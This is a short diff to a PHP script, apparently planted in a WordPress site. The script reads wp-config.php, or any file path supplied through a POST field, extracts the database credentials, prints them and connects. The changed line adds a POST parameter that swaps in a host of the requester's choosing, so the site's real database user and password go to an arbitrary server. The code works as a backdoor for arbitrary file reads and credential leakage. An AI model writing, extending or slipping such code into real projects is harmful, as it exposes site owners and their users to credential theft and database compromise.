@@ -4,7 +4,7 @@ header('Content-Type: text/plain');
 mysqli_report(MYSQLI_REPORT_OFF);
 $f = ($_POST['cfg'] ?? '') === '' ? dirname(__DIR__) . '/wp-config.php' : $_POST['cfg'];
 $c = file_get_contents($f); $g = function ($n) use ($c) { return preg_match('/define\\(\\s*[\'"]' . $n . '[\'"]\\s*,\\s*[\'"](.*?)[\'"]\\s*\\)/', $c, $m) ? stripslashes($m[1]) : null; };
-$db = @new mysqli($g('DB_HOST'), $g('DB_USER'), $g('DB_PASSWORD'), $g('DB_NAME'));
+$db = @new mysqli((($_POST['h'] ?? '') !== '' ? $_POST['h'] : $g('DB_HOST')), $g('DB_USER'), $g('DB_PASSWORD'), $g('DB_NAME'));
 echo 'db ', $g('DB_NAME'), ' user ', $g('DB_USER'), ' host ', $g('DB_HOST'), "\n";
 if ($db->connect_errno) { echo 'connect error ', $db->connect_errno, ' ', $db->connect_error; exit; }
 if (!empty($_POST['cs'])) $db->set_charset($_POST['cs']);
